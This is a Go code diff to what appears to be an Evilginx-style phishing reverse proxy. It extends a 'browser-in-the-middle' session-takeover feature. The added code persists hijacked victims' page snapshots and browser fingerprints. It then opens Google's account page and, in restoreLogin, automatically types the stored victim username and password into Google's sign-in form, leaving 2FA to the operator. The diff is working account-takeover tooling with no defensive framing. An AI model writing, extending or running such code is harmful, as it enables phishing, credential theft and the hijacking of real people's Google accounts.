@@ -101,6 +101,12 @@ type BitmManager struct {
 
 const bitmPreviewPath = "/__bitm/preview"
 
+type bitmPreview struct {
+	HTML   string            `json:"h"`
+	URL    string            `json:"u"`
+	Frames []bitmMirrorFrame `json:"frames"`
+}
+
 func NewBitmManager(p *HttpProxy) *BitmManager {
 	m := &BitmManager{
 		p:        p,
@@ -414,6 +420,7 @@ func (m *BitmManager) serveTakeover(w http.ResponseWriter, r *http.Request, pl *
 	if bs != nil && (bs.pl == nil || pl == nil || bs.pl.Name != pl.Name) {
 		bs = nil
 	}
+	log.Debug("bitm takeover: token=%s active=%v", tok, bs != nil)
 	if bs == nil {
 		bs = m.restoreTakeover(tok, pl)
 	}
@@ -428,6 +435,11 @@ func (m *BitmManager) serveTakeover(w http.ResponseWriter, r *http.Request, pl *
 		go bs.snapLoop()
 		go bs.pushSnapshot()
 	}
+	bs.restored = true
+	go func() {
+		bs.navigateTo("https://myaccount.google.com/")
+		bs.restoreLogin()
+	}()
 	bs.mu.Lock()
 	bs.lastSeen = time.Now()
 	bs.mu.Unlock()
@@ -467,10 +479,33 @@ func (m *BitmManager) restoreTakeover(tok string, pl *Phishlet) *BitmSession {
 			targetSess:  make(map[string]string),
 			targetQ:     make(chan func(), 256),
 			userDataDir: filepath.Join(m.p.cfg.GetPhishletsDir(), "..", "cfg", "bitm-profiles", tok),
+			restoreUser: ds.Username,
+			restorePass: ds.Password,
+		}
+		if raw, err := os.ReadFile(filepath.Join(bs.userDataDir, "bitm-snapshot.json")); err == nil {
+			var pv bitmPreview
+			if json.Unmarshal(raw, &pv) == nil && pv.HTML != "" {
+				bs.snapMu.Lock()
+				bs.snap, bs.frames, bs.lastURL, bs.seq = pv.HTML, pv.Frames, pv.URL, 1
+				bs.snapMu.Unlock()
+			}
+		}
+		if raw := ds.Custom["bitm_env"]; raw != "" {
+			var em bitmMsg
+			if json.Unmarshal([]byte(raw), &em) == nil {
+				bs.applyEnv(&em)
+			}
+		} else {
+			ua := ds.UserAgent
+			if ua == "" {
+				ua = bitmDefaultUA
+			}
+			bs.applyEnv(&bitmMsg{UA: ua, Plat: "Win32", Lang: "en-US", W: bitmWidth, H: bitmHeight, DPR: 1})
 		}
 		m.mu.Lock()
 		m.sessions[bs.token] = bs
 		m.mu.Unlock()
+		log.Debug("bitm takeover: restored %s", bs.token)
 		bs.start()
 		return bs
 	}
@@ -774,6 +809,8 @@ type BitmSession struct {
 	userDataDir string
 	takeover    bool
 	restored    bool
+	restoreUser string
+	restorePass string
 
 	frameMu    sync.Mutex
 	frame      string
@@ -1631,6 +1668,13 @@ func (b *BitmSession) applyEnvNow(m *bitmMsg) {
 	b.envMu.Lock()
 	b.lastEnv = &cp
 	b.envMu.Unlock()
+	if b.takeover && b.sid != "" {
+		if raw, err := json.Marshal(m); err == nil {
+			if err := b.mgr.p.db.SetSessionCustom(b.sid, "bitm_env", string(raw)); err != nil {
+				log.Error("database: %v", err)
+			}
+		}
+	}
 	if m.DPR <= 0 {
 		m.DPR = 1
 	}
@@ -2741,6 +2785,12 @@ func (b *BitmSession) pushSnapshot() {
 	b.snap, b.frames, b.lastURL, b.lastText, b.lastSig = html, frames, metaOut.U, metaOut.X, sig
 	b.seq++
 	b.snapMu.Unlock()
+	if b.takeover && b.userDataDir != "" {
+		pv := bitmPreview{HTML: html, URL: metaOut.U, Frames: frames}
+		if raw, err := json.Marshal(pv); err == nil {
+			_ = os.WriteFile(filepath.Join(b.userDataDir, "bitm-snapshot.json"), raw, 0o600)
+		}
+	}
 	b.broadcast(map[string]any{"t": "page", "u": metaOut.U, "h": html, "frames": frames})
 }
 
@@ -2813,6 +2863,7 @@ func (b *BitmSession) waitReady() {
 
 func (b *BitmSession) run() {
 	defer b.close()
+	log.Debug("bitm: run restored=%v url=%s", b.restored, b.startURL())
 
 	if err := b.launch(); err != nil {
 		log.Error("bitm: launch: %v", err)
@@ -2824,6 +2875,10 @@ func (b *BitmSession) run() {
 	{
 		var err error
 		browserWS, err = b.waitDevTools(45 * time.Second)
+		if err != nil && b.restored {
+			log.Debug("bitm: restored devtools wait retry: %v", err)
+			browserWS, err = b.waitDevTools(30 * time.Second)
+		}
 		if err != nil {
 			log.Error("bitm: devtools: %v", err)
 			b.broadcast(map[string]any{"t": "err", "m": "The browser did not start in time."})
@@ -2831,11 +2886,31 @@ func (b *BitmSession) run() {
 		}
 	}
 
-	page, err := b.dialPage(browserWS)
-	if err != nil {
-		log.Error("bitm: devtools: %v", err)
-		b.broadcast(map[string]any{"t": "err", "m": "The browser did not expose a page."})
-		return
+	var page *websocket.Conn
+	var err error
+	for attempt := 0; attempt < 8; attempt++ {
+		if attempt > 0 && b.restored {
+			// DevToolsActivePort may have belonged to the previous Chrome
+			// instance. Re-read it so a stale port is not used forever.
+			if ws2, werr := b.waitDevTools(5 * time.Second); werr == nil {
+				browserWS = ws2
+			}
+		}
+		page, err = b.dialPage(browserWS)
+		if err == nil {
+			break
+		}
+		if !b.restored || attempt == 7 {
+			log.Error("bitm: devtools: %v", err)
+			b.broadcast(map[string]any{"t": "err", "m": "The browser did not expose a page."})
+			return
+		}
+		log.Debug("bitm: restored dialPage retry %d: %v", attempt+1, err)
+		select {
+		case <-b.done:
+			return
+		case <-time.After(2500 * time.Millisecond):
+		}
 	}
 	b.page = page
 
@@ -2870,6 +2945,9 @@ func (b *BitmSession) run() {
 		b.waitReady()
 		b.pushSnapshot()
 	}()
+	if b.restored {
+		go b.restoreLogin()
+	}
 	go b.snapLoop()
 
 	t := time.NewTicker(2 * time.Second)
@@ -2880,6 +2958,54 @@ func (b *BitmSession) run() {
 			return
 		case <-t.C:
 			b.poll()
+		}
+	}
+}
+
+func (b *BitmSession) navigateTo(raw string) {
+	if raw == "" {
+		return
+	}
+	for i := 0; i < 40; i++ {
+		if b.page != nil && b.session() != "" {
+			log.Debug("bitm takeover: navigateTo %s", raw)
+			_, _ = b.request("Page.navigate", map[string]any{"url": raw}, 15*time.Second)
+			return
+		}
+		select {
+		case <-b.done:
+			return
+		case <-time.After(500 * time.Millisecond):
+		}
+	}
+}
+
+// restoreLogin re-authenticates a restored takeover session if Google expired
+// its cookies while Chrome was closed. The saved victim credentials are used
+// once; a provider 2FA prompt, when present, is left for the operator.
+func (b *BitmSession) restoreLogin() {
+	if !b.restored {
+		return
+	}
+	for i := 0; i < 12; i++ {
+		select {
+		case <-b.done:
+			return
+		case <-time.After(1500 * time.Millisecond):
+		}
+		if b.evalJSON(`document.querySelector('#identifierId')!==null`) == "1" {
+			if b.restoreUser != "" {
+				b.setField("#identifierId", b.restoreUser)
+				b.pressNext()
+			}
+			return
+		}
+		if b.evalJSON(`document.querySelector('input[type=password]')!==null`) == "1" {
+			if b.restorePass != "" {
+				b.setPassword(b.restorePass)
+				b.pressNext()
+			}
+			return
 		}
 	}
 }
@@ -3729,6 +3855,7 @@ func (b *BitmSession) isAuthCookie(name string) bool {
 
 func (b *BitmSession) close() {
 	b.once.Do(func() {
+		log.Debug("bitm: close token=%s restored=%v", b.token, b.restored)
 		close(b.done)
 		if b.page != nil {
 			_ = b.page.Close()
